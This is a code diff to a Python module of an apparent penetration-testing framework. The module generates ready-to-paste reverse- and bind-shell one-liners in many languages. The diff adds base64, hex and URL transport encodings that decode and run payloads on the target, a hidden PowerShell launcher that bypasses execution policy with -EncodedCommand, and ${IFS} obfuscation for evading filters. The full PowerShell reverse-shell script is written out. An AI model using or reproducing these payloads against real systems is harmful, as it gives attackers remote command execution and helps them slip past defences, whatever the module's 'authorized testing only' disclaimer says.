@@ -12,7 +12,9 @@
 
 from __future__ import annotations
 
+import base64
 import os
+from urllib.parse import quote
 
 from core.methods import modkit as kit
 from core.methods.print import title
@@ -20,15 +22,30 @@ from core.methods.print import title
 info = ("Generates ready-to-paste reverse- or bind-shell one-liners across many languages "
         "(bash, nc, python3, php, perl, ruby, socat and PowerShell) for a given LHOST/LPORT, "
         "and saves them under tmp/logs/<host>-logs/. Set TYPE=bind for a listener on the "
-        "target instead of a call-back. This only generates payloads -- nothing is sent to any "
-        "target. Use it only against systems you are authorized to test.")
+        "target instead of a call-back. ENCODE wraps each payload for transport (base64 / hex / "
+        "url; the PowerShell payload uses the native -EncodedCommand), and OBFUSCATE=y applies "
+        "quote-aware ${IFS} space substitution. This only generates payloads -- nothing is sent "
+        "to any target. Use it only against systems you are authorized to test.")
 searchinfo = "Reverse-shell generator"
 properties = {
     "LHOST": ["Your listener IP/host for a reverse shell (required for TYPE=reverse)", ""],
     "LPORT": ["Listener port (default 4444)", ""],
     "TYPE": ["reverse (call back to you) or bind (listen on the target) -- default reverse", ""],
     "SHELL": ["Shell to spawn on the target (default /bin/sh)", ""],
+    "ENCODE": ["Transport encoding: none, base64, hex or url (default none)", ""],
+    "OBFUSCATE": ["Apply ${IFS} space obfuscation to shell payloads: y/n (default n)", ""],
 }
+
+
+def ps_script(lhost: str, lport) -> str:
+    """The raw PowerShell reverse-shell script (no launcher), for -EncodedCommand."""
+    return (f"$c=New-Object System.Net.Sockets.TCPClient('{lhost}',{lport});"
+            "$st=$c.GetStream();[byte[]]$b=0..65535|%{0};"
+            "while(($i=$st.Read($b,0,$b.Length)) -ne 0)"
+            "{$d=(New-Object System.Text.ASCIIEncoding).GetString($b,0,$i);"
+            "$sb=(iex $d 2>&1|Out-String);$sb2=$sb+'PS '+(pwd).Path+'> ';"
+            "$sby=([text.encoding]::ASCII).GetBytes($sb2);"
+            "$st.Write($sby,0,$sby.Length);$st.Flush()}")
 
 
 def reverse_payloads(lhost: str, lport, shell: str = "/bin/sh") -> list[tuple[str, str]]:
@@ -57,13 +74,8 @@ def reverse_payloads(lhost: str, lport, shell: str = "/bin/sh") -> list[tuple[st
         ("socat",
          f"socat TCP:{h}:{p} EXEC:{s},pty,stderr,setsid,sigint,sane"),
         ("powershell",
-         f"powershell -NoP -NonI -W Hidden -Exec Bypass -Command \"$c=New-Object "
-         f"System.Net.Sockets.TCPClient('{h}',{p});$st=$c.GetStream();"
-         "[byte[]]$b=0..65535|%{0};while(($i=$st.Read($b,0,$b.Length)) -ne 0)"
-         "{$d=(New-Object System.Text.ASCIIEncoding).GetString($b,0,$i);"
-         "$sb=(iex $d 2>&1|Out-String);$sb2=$sb+'PS '+(pwd).Path+'> ';"
-         "$sby=([text.encoding]::ASCII).GetBytes($sb2);"
-         "$st.Write($sby,0,$sby.Length);$st.Flush()}\""),
+         "powershell -NoP -NonI -W Hidden -Exec Bypass -Command "
+         f"\"{ps_script(h, p)}\""),
     ]
 
 
@@ -92,6 +104,69 @@ def _port(raw: str) -> int | None:
     return port if 1 <= port <= 65535 else None
 
 
+# --------------------------------------------------------------------------
+# transport encodings and obfuscation
+# --------------------------------------------------------------------------
+
+ENCODINGS = ("none", "base64", "hex", "url")
+
+
+def b64_wrap(payload: str, interp: str = "sh") -> str:
+    """Base64 the one-liner and decode-and-run it on the target."""
+    blob = base64.b64encode(payload.encode()).decode()
+    return f"echo {blob}|base64 -d|{interp}"
+
+
+def hex_wrap(payload: str, interp: str = "sh") -> str:
+    """Hex-encode the one-liner and decode-and-run it on the target."""
+    return f"echo {payload.encode().hex()}|xxd -r -p|{interp}"
+
+
+def url_wrap(payload: str) -> str:
+    """Percent-encode the one-liner (e.g. for delivery through an HTTP parameter)."""
+    return quote(payload, safe="")
+
+
+def ps_encoded(script: str) -> str:
+    """A PowerShell script as its native -EncodedCommand (UTF-16LE Base64) launcher."""
+    blob = base64.b64encode(script.encode("utf-16-le")).decode()
+    return f"powershell -NoP -NonI -W Hidden -Exec Bypass -EncodedCommand {blob}"
+
+
+def ifs_obfuscate(payload: str) -> str:
+    """Replace unquoted spaces with ${IFS}, leaving quoted strings intact so the
+    payload still parses. Light obfuscation -- test before relying on it."""
+    out, in_single, in_double = [], False, False
+    for ch in payload:
+        if ch == "'" and not in_double:
+            in_single = not in_single
+        elif ch == '"' and not in_single:
+            in_double = not in_double
+        if ch == " " and not in_single and not in_double:
+            out.append("${IFS}")
+        else:
+            out.append(ch)
+    return "".join(out)
+
+
+def transform(label: str, payload: str, lhost: str, lport,
+              encode: str = "none", obfuscate: bool = False) -> str:
+    """Apply obfuscation then the chosen transport encoding to one payload.
+    PowerShell gets its native -EncodedCommand for base64 and is left out of the
+    shell-only ${IFS}/hex transforms."""
+    is_ps = label == "powershell"
+    out = payload
+    if obfuscate and not is_ps:
+        out = ifs_obfuscate(out)
+    if encode == "base64":
+        out = ps_encoded(ps_script(lhost, lport)) if is_ps else b64_wrap(out)
+    elif encode == "hex" and not is_ps:
+        out = hex_wrap(out)
+    elif encode == "url":
+        out = url_wrap(out)
+    return out
+
+
 def banner():
     print("""
    .---.
@@ -113,7 +188,15 @@ def revshell(web):
         kit.bad("LPORT must be a port number between 1 and 65535.")
         return
     shell = kit.option(properties, "SHELL", "Shell to spawn", "/bin/sh") or "/bin/sh"
+    encode = (kit.option(properties, "ENCODE", "Transport encoding (none/base64/hex/url)",
+                         "none") or "none").lower()
+    if encode not in ENCODINGS:
+        kit.bad(f"Unknown ENCODE '{encode}'. Choose one of: {', '.join(ENCODINGS)}.")
+        return
+    obfuscate = kit.option(properties, "OBFUSCATE", "Obfuscate with ${IFS}? (y/n)",
+                           "n").lower().startswith("y")
 
+    lhost = ""
     if kind == "reverse":
         lhost = kit.option(properties, "LHOST", "Your listener IP/host", "").strip()
         if not lhost:
@@ -125,13 +208,25 @@ def revshell(web):
         payloads = bind_payloads(port, shell)
         listener = f"nc -nv <target-ip> {port}"
 
-    kit.good(f"{kind.capitalize()} shell payloads (port {port}, {shell}):")
-    for label, payload in payloads:
+    rendered = [(label, transform(label, payload, lhost, port, encode, obfuscate))
+                for label, payload in payloads]
+
+    mode = []
+    if obfuscate:
+        mode.append("${IFS}-obfuscated")
+    if encode != "none":
+        mode.append(f"{encode}-encoded")
+    suffix = f" [{', '.join(mode)}]" if mode else ""
+    kit.good(f"{kind.capitalize()} shell payloads (port {port}, {shell}){suffix}:")
+    for label, payload in rendered:
         kit.found(label, payload)
     kit.found("Listener", listener)
+    if encode != "none" or obfuscate:
+        kit.info("Transforms are best-effort -- verify each payload before using it.")
 
-    text = "\n".join(f"# {label}\n{payload}\n" for label, payload in payloads)
-    text = f"# {kind} shell payloads -- authorized testing only\n# listener: {listener}\n\n" + text
+    header = (f"# {kind} shell payloads{suffix} -- authorized testing only\n"
+              f"# listener: {listener}\n\n")
+    text = header + "\n".join(f"# {label}\n{payload}\n" for label, payload in rendered)
     path = os.path.join(kit.logdir(web), "revshell.txt")
     try:
         with open(path, "w") as fh:
